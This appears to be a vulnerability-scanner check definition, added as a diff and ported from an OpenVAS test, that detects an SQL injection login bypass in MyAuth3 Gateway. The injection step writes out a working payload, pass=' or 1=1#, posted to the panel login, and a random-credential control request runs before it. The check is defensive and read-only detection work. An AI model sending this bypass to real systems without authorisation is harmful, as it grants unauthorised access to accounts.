@@ -1,0 +1,109 @@
+# MyAuth3 Gateway login "pass" parameter SQL injection (no CVE)
+#
+# The gateway's panel login pastes the password into its SQL query, so `' or 1=1#` logs in without valid
+# credentials and shows the user panel.
+#
+# Detection (QoD 75):
+#   1. GET /index.php must carry the ">MyAuth3 Gateway</" title (product gate).
+#   2. Control: POST /index.php?console=panel with a random user and password must NOT show the user panel.
+#   3. POST the same form with pass=' or 1=1# : the page must show the panel markers ("cotas", ">Alterar",
+#      "senha&"). A server that answers the panel to every POST fails the control. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_myauth3_gateway_blind_sql_inj_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.801980); improvement: a random-credential control against accept-all servers.
+uid: 8257f364-850f-4a83-93f7-ee2d4d7a86c2
+name: "MyAuth3 Gateway login pass parameter SQL injection"
+description: |
+  The MyAuth3 Gateway panel login builds its SQL query from the password field without escaping it. This check
+  confirms the gateway's login page, then posts the login form with random credentials (which must not open the
+  user panel) and with a password of ' or 1=1# . The finding is reported when only the injected request returns
+  the user panel (quota and password-change links). The requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [myauth3, php, mysql, sqli, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/49955"
+  # OpenVAS/Greenbone NASL 2011/gb_myauth3_gateway_blind_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ u: rand_hex(6), p: rand_hex(8) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: gate
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/index.php?console=panel"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "panel_cmd=auth&r=ok&user=nx{{g.u}}&pass=nx{{g.p}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'type_of(gate.body) == "string" && gate.status == 200 && stridx(gate.body, ">MyAuth3 Gateway</") >= 0'
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/index.php?console=panel"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "panel_cmd=auth&r=ok&user=pingpong&pass=%27+or+1%3D1%23"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status == 200 && type_of(ctl.body) == "string" && stridx(ctl.body, "cotas") < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, "cotas") >= 0 && stridx(b, ">Alterar") >= 0 && stridx(b, "senha&") >= 0 && stridx(c, "cotas") < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "MyAuth3 Gateway login pass parameter SQL injection"
+        description: "Posting the MyAuth3 Gateway login form with the password ' or 1=1# opened the user panel, while random credentials did not: the password reaches an SQL query unescaped."
+        remediation: "Upgrade MyAuth3 Gateway to a release that escapes the login fields, or restrict access to the panel."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /index.php?console=panel with pass=' or 1=1# returned the user panel (quota and password-change links); random credentials did not"
+      stop: true
